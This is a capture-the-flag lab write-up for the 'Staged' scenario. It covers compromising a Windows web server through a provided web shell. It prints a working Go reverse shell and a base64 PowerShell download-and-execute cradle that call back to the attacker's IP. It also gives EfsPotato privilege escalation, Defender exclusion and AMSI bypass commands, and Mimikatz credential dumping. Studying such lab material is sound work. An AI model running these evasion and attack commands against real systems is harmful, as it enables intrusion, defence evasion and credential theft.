@@ -1,0 +1,244 @@
+#+TITLE: Hack Smarter Labs — Staged — Writeup
+#+AUTHOR:
+#+DATE: 2026-12-14
+#+OPTIONS: toc:2 num:t
+
+* Scenario and scope
+Black-box pentest against two hosts:
+- =web.hacksmarter=: public Windows Web Server, the entry point. Windows Defender is on.
+- =sqlsrv.hacksmarter=: internal Linux MySQL server.
+
+Goal: retrieve the final flag from =sqlsrv.hacksmarter=.
+Provided starting point: a web shell on =web.hacksmarter=
+(=http://web.hacksmarter/hacksmarter/shell.php?cmd===).
+
+Attacker setup: Kali, tun0 IP =10.200.141.238=.
+
+* Recon
+rustscan/nmap on both hosts.
+- =web.hacksmarter=: ports 80, 443, 3389 open.
+- =sqlsrv.hacksmarter=: only 22 reachable from outside (3306 is internal,
+  reachable only after the tunnel).
+
+#+begin_src sh
+rustscan -b 500 -a web.hacksmarter -- -sC -sV -Pn
+rustscan -b 500 -a sqlsrv.hacksmarter -- -sC -sV -Pn
+#+end_src
+
+* Shell as j.smith on web.hacksmarter
+** Checking the web shell
+#+begin_src sh
+curl 'http://web.hacksmarter/hacksmarter/shell.php?cmd=whoami'
+#+end_src
+Response: =j.smith=. Unprivileged user.
+
+** Custom reverse shell (Defender bypass)
+Defender is on, so no "famous" payloads. We use a reverse shell written in Go,
+compiled for Windows, which is currently not detected.
+
+=reverse.go= (concept):
+#+begin_src go
+package main
+
+import (
+    "net"
+    "os/exec"
+)
+
+func main() {
+    c, _ := net.Dial("tcp", "10.200.141.238:443")
+    cmd := exec.Command("powershell")
+    cmd.Stdin = c
+    cmd.Stdout = c
+    cmd.Stderr = c
+    cmd.Run()
+}
+#+end_src
+
+Cross-platform build from Kali:
+#+begin_src sh
+GOOS=windows GOARCH=amd64 CGO_ENABLED=0 go build -o reverse.exe reverse.go
+#+end_src
+
+Why Go: a compiled language that is less "signatured" than well-known payloads,
+and a custom static binary has no signatures in AV databases.
+
+** Delivery chain
+1. Listener on Kali (netcat; Penelope as an alternative):
+   #+begin_src sh
+   nc -lvnp 443
+   #+end_src
+2. Web server to serve the binary:
+   #+begin_src sh
+   python3 -m http.server 80
+   #+end_src
+3. PowerShell payload that downloads and runs the reverse shell. Encode it in
+   base64 (UTF-16LE) to avoid issues with special characters in the web shell:
+   #+begin_src sh
+   printf '%s' 'IWR http://10.200.141.238/reverse.exe -OutFile $env:TEMP\reverse.exe; Start-Process $env:TEMP\reverse.exe' \
+     | iconv -f UTF-8 -t UTF-16LE \
+     | base64 -w 0
+   #+end_src
+4. Execute through the web shell with =powershell.exe -e <base64>=:
+   #+begin_src sh
+   curl 'http://web.hacksmarter/hacksmarter/shell.php?cmd=powershell.exe+-e+<BASE64>'
+   #+end_src
+
+The binary is downloaded (GET 200 in the web server log) and executed; the
+listener receives a session as =j.smith=.
+
+*** Note on the download (Invoke-WebRequest)
+Errors hit and their causes:
+- =DirectoryNotFoundException= on =C:\Temp\...=: IWR does not create the
+  destination folder. Fix: use an existing/writable folder, e.g. =$env:TEMP=,
+  or create it first with =New-Item -ItemType Directory=.
+- =Unable to connect to the remote server= when using =https://=: the Python
+  web server only speaks HTTP. Use =http://=, not =https://=.
+- Folders always writable by the user: =$env:TEMP=, =$env:USERPROFILE=,
+  =$env:APPDATA=, =$env:LOCALAPPDATA=, =$env:PUBLIC=.
+
+* Privilege Escalation to NT AUTHORITY\SYSTEM
+** Why it is needed
+As =j.smith= (a normal user) we cannot read LSASS memory. Extracting the other
+users' credentials requires SYSTEM.
+
+** The privilege abused: SeImpersonatePrivilege
+Check the privileges:
+#+begin_src powershell
+whoami /priv
+#+end_src
+=SeImpersonatePrivilege= is enabled.
+
+This privilege lets a process *impersonate* the security context of a client
+that connects to it. It is legitimate (needed by services acting on behalf of
+a user), but the "Potato" family of exploits turns it against the system.
+
+** How EfsPotato works (mechanism)
+1. *Coercion*: the exploit invokes, over RPC, a function of the EFS service
+   (Encrypting File System, MS-EFSR). This forces a service running as
+   =NT AUTHORITY\SYSTEM= to authenticate to a named-pipe endpoint controlled by
+   the exploit on the same machine.
+2. *Token capture*: when the SYSTEM service connects, it brings its security
+   token with it. Thanks to =SeImpersonatePrivilege=, the exploit process can
+   call =ImpersonateNamedPipeClient= and *assume* that token. From then on the
+   thread "is" SYSTEM.
+3. *Execution*: with the SYSTEM token in hand, the exploit uses
+   =CreateProcessWithToken= / =CreateProcessAsUser= to launch a command of our
+   choice, which inherits the SYSTEM context.
+
+In short: you do not "become" SYSTEM in the abstract — you force a Windows
+component that *already is* SYSTEM to hand over its token, and reuse it to run
+a process of your own.
+
+** Why EfsPotato (and not a ready-made exe)
+Defender is aggressive: a precompiled Potato =.exe= is deleted on the fly.
+EfsPotato ships as C# source (=.cs=) and is *compiled on the target* with the
+=csc.exe= compiler already present in Windows (.NET Framework), bypassing
+detection on known binaries.
+
+** Practical steps
+1. Transfer the source to the target:
+   #+begin_src powershell
+   cd $env:TEMP
+   Invoke-WebRequest -Uri "http://10.200.141.238/EfsPotato.cs" -OutFile "EfsPotato.cs"
+   #+end_src
+2. Locate the C# compiler:
+   #+begin_src powershell
+   ls C:\Windows\Microsoft.Net\Framework\
+   #+end_src
+   Typically: =C:\Windows\Microsoft.Net\Framework\v4.0.30319\csc.exe=.
+3. Compile:
+   #+begin_src powershell
+   C:\Windows\Microsoft.Net\Framework\v4.0.30319\csc.exe /platform:x86 EfsPotato.cs -nowarn:1691,618
+   #+end_src
+   - =/platform:x86=: forces a 32-bit build (required by the exploit).
+   - =-nowarn:1691,618=: silences harmless warnings so the build does not stop.
+4. Run the exploit to launch the reverse shell as SYSTEM:
+   #+begin_src powershell
+   .\EfsPotato.exe "cmd.exe /C C:\Users\j.smith\AppData\Local\Temp\reverse.exe"
+   #+end_src
+
+** Note on listeners: netcat vs Penelope
+- Penelope: a single listener accepts multiple connections and spawns multiple
+  sessions automatically; handy when the SYSTEM shell reconnects.
+- netcat: handles a single connection. To catch the new SYSTEM shell it is
+  easier to use a *second binary* pointing to a *different port* and a second
+  listener:
+  #+begin_src sh
+  sed 's/:443"/:4444"/' reverse.go > reverse2.go
+  GOOS=windows GOARCH=amd64 CGO_ENABLED=0 go build -o reverse2.exe reverse2.go
+  nc -lvnp 4444
+  #+end_src
+  then =.\EfsPotato.exe "cmd.exe /C ...\reverse2.exe"=.
+
+Confirm SYSTEM was obtained:
+#+begin_src powershell
+whoami
+#+end_src
+Expected: =nt authority\system=.
+
+* Dumping credentials with Mimikatz
+** Goal
+From SYSTEM, read LSASS to extract the NTLM hashes of logged-on users (we care
+about =p.richardson=), to be cracked for access to the DB.
+
+** Obstacle 1: Defender deletes the binary on disk
+Mitigation used (possible because we are SYSTEM): exclude a folder from file
+scanning, then download Mimikatz there.
+#+begin_src powershell
+Add-MpPreference -ExclusionPath C:\Users\j.smith
+cd C:\Users\j.smith
+Invoke-WebRequest -Uri "http://10.200.141.238/mimikatz.exe" -OutFile "mimikatz.exe"
+Test-Path mimikatz.exe
+#+end_src
+Note: =Set-MpPreference -DisableRealtimeMonitoring $true= is often blocked by
+tamper protection; a path exclusion is more reliable. The =mimikatz.exe= used
+is the x86 build (=mimikatz 2.2.0 (x86)=), consistent with EfsPotato compiled
+=/platform:x86=.
+
+** Obstacle 2: AMSI blocks the command in PowerShell
+Even just *typing* the string =sekurlsa::logonpasswords= in PowerShell trips
+AMSI (=ScriptContainedMaliciousContent=): AMSI inspects the text of every line,
+and that string is a known signature. The block happens upstream, before the
+binary even runs.
+
+** Obstacle 3: non-interactive shell
+In a netcat reverse shell (and, on this host, even with the failed Penelope
+upgrade) the interactive =mimikatz #= prompt does not receive stdin properly:
+typed commands end up in PowerShell and raise =CommandNotFoundException=.
+Penelope's PTY upgrade (ConPtyShell) fails here because Defender/AMSI blocks the
+injection of the =Invoke-ConPtyShell.ps1= script.
+
+** Solution: in-memory AMSI bypass + commands as arguments
+Disable AMSI in the current session (type/field names split so we are not
+blocked while writing the bypass itself):
+#+begin_src powershell
+$t="System.Management.Automation.Amsi"+"Utils"; $f="amsi"+"InitFailed"
+[Ref].Assembly.GetType($t).GetField($f,'NonPublic,Static').SetValue($null,$true)
+#+end_src
+This writes =true= into the internal field PowerShell checks to decide whether
+AMSI is active: PowerShell believes AMSI init failed and stops scanning.
+(No output = success.)
+
+Then run Mimikatz passing the commands as *arguments on the same line* (no
+interactive prompt, no stdin problem):
+#+begin_src powershell
+.\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
+#+end_src
+Mistakes to avoid:
+- Do not run =.\mimikatz.exe= alone and then type the commands on separate
+  lines: they end up in PowerShell.
+- Keep everything on a single line; the quotes around each =::= command are
+  required.
+- Every new session starts with AMSI active again: re-apply the bypass first.
+
+In the output, look for the =p.richardson= block and its =NTLM= line.
+
+* Next steps (to be completed)
+- Crack p.richardson's NTLM hash:
+  #+begin_src sh
+  hashcat -a 0 -m 1000 '<HASH>' /usr/share/wordlists/rockyou.txt
+  #+end_src
+- Tunnel into the internal network (Ligolo-ng or SOCKS) to reach port 3306 on
+  sqlsrv.hacksmarter.
+- Connect to MySQL as p.richardson and read the final flag.
